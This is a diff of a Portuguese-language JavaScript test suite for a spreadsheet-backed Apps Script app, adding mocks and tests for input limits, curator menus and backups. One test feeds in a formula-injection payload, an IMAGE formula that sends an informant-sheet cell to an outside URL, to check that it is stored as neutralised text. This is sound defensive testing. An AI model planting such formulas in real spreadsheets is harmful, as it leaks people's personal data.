@@ -19,12 +19,16 @@ function faixa(aba, r, c, nr, nc) {
       });
       return this;
     },
-    setNumberFormat() { return this; }
+    setNumberFormat(f) {
+      for (let i = 0; i < nr; i++) aba.formatos[r + i] = f;
+      return this;
+    }
   };
 }
 function criarAba(nome, dados) {
   const aba = {
     dados,
+    formatos: {},
     getName: () => nome,
     getLastRow: () => aba.dados.length,
     getLastColumn: () => Math.max(0, ...aba.dados.map((l) => l.length)),
@@ -35,15 +39,57 @@ function criarAba(nome, dados) {
   return aba;
 }
 
-function ambiente({ ordemPassagens, lockOcupado } = {}) {
+function criarPlanilha(ordemPassagens) {
   const abas = {};
   Object.keys(CABECALHOS).forEach((n) => { abas[n] = criarAba(n, [(n === 'Passagens' && ordemPassagens) || CABECALHOS[n].slice()]); });
   abas.Turmas.dados.push(['1998', 'Turma Teste']);
+  const ss = { abas, ativa: null, selecao: [], dono: 'cinf.instrucoes@gmail.com',
+    getSheetByName: (n) => abas[n] || null,
+    getActiveSheet: () => ss.ativa,
+    getId: () => 'ss-id', getName: () => 'Memória Instrutores C Inf',
+    getOwner: () => (ss.dono ? { getEmail: () => ss.dono } : null) };
+  ss.ativa = abas.Passagens;
+  abas.Passagens.getActiveRangeList = () => ({ getRanges: () => ss.selecao.map(([r, n]) => ({ getRow: () => r, getNumRows: () => n })) });
+  abas.Militares.getActiveRangeList = abas.Passagens.getActiveRangeList;
+  abas.Alertas.getActiveRangeList = abas.Passagens.getActiveRangeList;
+  return ss;
+}
+
+function criarDrive() {
+  const arquivos = [];
+  const pasta = { getFiles() { let i = 0; const vivos = arquivos.filter((a) => !a.lixo); return { hasNext: () => i < vivos.length, next: () => vivos[i++] }; } };
+  const arquivo = (id, nome, criado) => ({ id, nome, criado, lixo: false, getId: () => id, getName: () => nome,
+    getDateCreated: () => criado, setTrashed(v) { this.lixo = v; } });
+  let n = 0;
+  return {
+    arquivos, arquivo,
+    getFoldersByName: () => { let dado = false; return { hasNext: () => !dado, next: () => { dado = true; return pasta; } }; },
+    createFolder: () => pasta,
+    getFileById: (id) => arquivos.find((a) => a.id === id) ||
+      { makeCopy: (nome) => { const f = arquivo('copia' + (++n), nome, new Date(2027, 0, 1 + n)); arquivos.push(f); return f; } }
+  };
+}
+
+function ambiente({ ordemPassagens, lockOcupado, planilhaId } = {}) {
+  const ativa = criarPlanilha(ordemPassagens);
+  const outra = criarPlanilha();
+  const ss = planilhaId ? outra : ativa;
+  const abas = ss.abas;
   const cache = new Map();
+  const alertas = [];
+  const gatilhos = [];
+  const sessao = { efetivo: 'cinf.instrucoes@gmail.com', ativo: 'curador@x.com' };
+  const drive = criarDrive();
+  const ui = { alert: (...a) => { alertas.push(a.length > 1 ? a[1] : a[0]); return 'YES'; }, ButtonSet: { YES_NO: 'YN' }, Button: { YES: 'YES' } };
   const ctx = vm.createContext({
     console: { error() {}, log() {} },
-    SpreadsheetApp: { getActiveSpreadsheet: () => ({ getSheetByName: (n) => abas[n] || null }) },
-    PropertiesService: { getScriptProperties: () => ({ getProperty: () => null }) },
+    SpreadsheetApp: { getActiveSpreadsheet: () => ativa, openById: () => outra, getUi: () => ui },
+    PropertiesService: { getScriptProperties: () => ({ getProperty: (k) => (k === 'PLANILHA_ID' && planilhaId ? planilhaId : null) }) },
+    Session: { getActiveUser: () => ({ getEmail: () => sessao.ativo }), getEffectiveUser: () => ({ getEmail: () => sessao.efetivo }) },
+    DriveApp: drive,
+    ScriptApp: { getProjectTriggers: () => gatilhos,
+      newTrigger: (f) => { const t = { timeBased: () => t, everyDays: () => t, atHour: () => t, inTimezone: () => t,
+        create: () => { gatilhos.push({ getHandlerFunction: () => f }); } }; return t; } },
     CacheService: { getScriptCache: () => ({ get: (k) => (cache.has(k) ? cache.get(k) : null), put: (k, v) => cache.set(k, v), remove: (k) => cache.delete(k) }) },
     LockService: { getScriptLock: () => ({ waitLock() { if (lockOcupado) throw new Error('timeout'); }, releaseLock() {} }) },
     ContentService: { MimeType: { JSON: 'json' }, createTextOutput: (s) => ({ conteudo: s, setMimeType() { return this; } }) },
@@ -58,7 +104,11 @@ function ambiente({ ordemPassagens, lockOcupado } = {}) {
     const [cab, ...resto] = abas[n].dados;
     return resto.map((l) => Object.fromEntries(cab.map((h, i) => [h, l[i]])));
   };
-  return { abas, cache, post, get, linhas };
+  const linhasDe = (s2, n) => {
+    const [cab, ...resto] = s2.abas[n].dados;
+    return resto.map((l) => Object.fromEntries(cab.map((h, i) => [h, l[i]])));
+  };
+  return { abas, cache, post, get, linhas, ctx, ativa, outra, alertas, gatilhos, sessao, drive, linhasDe };
 }
 
 const AUTO = { tipo: 'REGISTRAR', idEnvio: 'teste-1',
@@ -169,4 +219,116 @@ test('colunas fora da ordem do modelo: lê e grava pelo nome do cabeçalho', () 
     informante: Object.assign({}, AUTO.informante, { chave: null }) };
   assert.equal(amb.post(contest).ok, true);
   assert.equal(amb.linhas('Passagens').find((p) => p.id === ps[1].id).status, 'DIVERGENTE');
+});
+
+// ---------- Fix round 1 ----------
+
+test('doPost: fórmula no corpo inválido e no nome vira texto neutralizado, com formato texto', () => {
+  const amb = ambiente();
+  const corpo = '=IMAGE("https://x/?"&Informantes!A2)';
+  amb.post(corpo);
+  const log = amb.abas.Log;
+  assert.equal(log.dados[1][CABECALHOS.Log.indexOf('json')], "'" + corpo);
+  assert.equal(log.formatos[2], '@');
+  const sub = JSON.parse(JSON.stringify(AUTO));
+  sub.itens[1].nomeGuerra = '=1+1';
+  amb.post(sub);
+  const mil = amb.abas.Militares.dados.find((l) => String(l[1]).includes('1+1'));
+  assert.equal(mil[1], "'=1+1");
+  // Leitura devolve o valor original (round-trip): o informante pode confirmar pelo token.
+  const c = amb.get({ acao: 'confirmacao', token: mil[CABECALHOS.Militares.indexOf('token')] });
+  assert.equal(c.militar.nomeGuerra, '=1+1');
+});
+
+test('doPost: lock ocupado grava no Log neutralizado e em formato texto', () => {
+  const amb = ambiente({ lockOcupado: true });
+  const sub = Object.assign({}, AUTO, { idEnvio: '=HYPERLINK("x")' });
+  amb.post(sub);
+  const linha = amb.abas.Log.dados[1];
+  assert.equal(linha[CABECALHOS.Log.indexOf('id_envio')], "'=HYPERLINK(\"x\")");
+  assert.equal(amb.abas.Log.formatos[2], '@');
+});
+
+test('doPost: excesso de tamanho é recusado antes do lock, com Log curto', () => {
+  const amb = ambiente();
+  const sub = JSON.parse(JSON.stringify(AUTO));
+  sub.informante.nomeGuerra = 'x'.repeat(300);
+  const r = amb.post(sub);
+  assert.equal(r.ok, false);
+  assert.match(r.erros[0], /longo demais/);
+  const log = amb.linhas('Log')[0];
+  assert.equal(log.id_envio, 'teste-1');
+  assert.ok(log.json.length <= 2000);
+  assert.equal(amb.linhas('Passagens').length, 0);
+  const grande = amb.post('{"a":"' + 'y'.repeat(120000) + '"}');
+  assert.match(grande.erros[0], /grande/);
+  assert.ok(amb.linhas('Log')[1].json.length <= 2000);
+});
+
+test('menu usa a planilha ativa mesmo com PLANILHA_ID; doPost usa PLANILHA_ID', () => {
+  const amb = ambiente({ planilhaId: 'outra' });
+  amb.post(AUTO);
+  assert.equal(amb.linhasDe(amb.outra, 'Passagens').length, 2);
+  assert.equal(amb.linhasDe(amb.ativa, 'Passagens').length, 0);
+  amb.ativa.abas.Passagens.dados.push(CABECALHOS.Passagens.map((h) => ({ id: 'pz', chave: 'm', ano: '2009', status: 'PENDENTE' })[h] || ''));
+  amb.ativa.selecao = [[2, 1]];
+  amb.ctx.curadoriaAprovar();
+  const p = amb.linhasDe(amb.ativa, 'Passagens')[0];
+  assert.equal(p.status, 'CONFIRMADO');
+  assert.equal(p.confirmado_por, 'CURADOR:curador@x.com');
+});
+
+test('menu: lock ocupado mostra aviso amigável e não grava', () => {
+  const amb = ambiente({ lockOcupado: true });
+  amb.ativa.abas.Passagens.dados.push(CABECALHOS.Passagens.map((h) => ({ id: 'pz', status: 'PENDENTE' })[h] || ''));
+  amb.ativa.selecao = [[2, 1]];
+  amb.ctx.curadoriaAprovar();
+  assert.match(amb.alertas[amb.alertas.length - 1], /ocupada/);
+  assert.equal(amb.linhas('Passagens')[0].status, 'PENDENTE');
+  amb.ativa.ativa = amb.ativa.abas.Militares;
+  amb.ativa.abas.Militares.dados.push(['m_a', 'A'], ['m_b', 'B']);
+  amb.ativa.selecao = [[2, 2]];
+  amb.ctx.curadoriaMesclar();
+  assert.match(amb.alertas[amb.alertas.length - 1], /ocupada/);
+});
+
+test('menu: mesclar remapeia referências na planilha', () => {
+  const amb = ambiente();
+  const m = amb.ativa.abas;
+  m.Militares.dados.push(['m_a', 'A', '', '', 'ta'], ['m_b', 'B', '', '', 'tb']);
+  const P = (o) => CABECALHOS.Passagens.map((h) => (o[h] === undefined ? '' : o[h]));
+  m.Passagens.dados.push(P({ id: 'p1', chave: 'm_c', ano: '2009', postos: 'Cap', funcoes: 'INSTRUTOR', status: 'PENDENTE', informado_por: 'm_b' }));
+  m.Informantes.dados.push(CABECALHOS.Informantes.map((h) => ({ whatsapp: '5521911112222', chave: 'm_b', modo: 'PROPRIO' })[h] || ''));
+  amb.ativa.ativa = m.Militares;
+  amb.ativa.selecao = [[2, 2]];
+  amb.ctx.curadoriaMesclar();
+  assert.equal(amb.linhas('Passagens')[0].informado_por, 'm_a');
+  assert.equal(amb.linhas('Informantes')[0].chave, 'm_a');
+});
+
+test('instalarGatilhoBackup só para o dono da planilha', () => {
+  const amb = ambiente();
+  amb.sessao.efetivo = 'curador@x.com';
+  amb.ctx.instalarGatilhoBackup();
+  assert.equal(amb.gatilhos.length, 0);
+  assert.match(amb.alertas[0], /cinf\.instrucoes@gmail\.com/);
+  amb.sessao.efetivo = 'CINF.instrucoes@gmail.com';
+  amb.ctx.instalarGatilhoBackup();
+  assert.equal(amb.gatilhos.length, 1);
+  amb.ctx.instalarGatilhoBackup();
+  assert.equal(amb.gatilhos.length, 1);
+  amb.ativa.dono = null;
+  amb.gatilhos.length = 0;
+  amb.ctx.instalarGatilhoBackup();
+  assert.equal(amb.gatilhos.length, 0);
+});
+
+test('criarBackupDiario só manda para a lixeira cópias com o prefixo de backup', () => {
+  const amb = ambiente();
+  for (let i = 0; i < 30; i++) amb.drive.arquivos.push(amb.drive.arquivo('b' + i, 'Backup Memória C Inf — 2026-01-' + i, new Date(2026, 0, 1 + i)));
+  amb.drive.arquivos.push(amb.drive.arquivo('alheio', 'Documento pessoal', new Date(2000, 0, 1)));
+  amb.ctx.criarBackupDiario();
+  const copia = amb.drive.arquivos.find((a) => a.id === 'copia1');
+  assert.match(copia.nome, /^Backup Memória C Inf — /);
+  assert.deepEqual(amb.drive.arquivos.filter((a) => a.lixo).map((a) => a.id), ['b0']);
 });
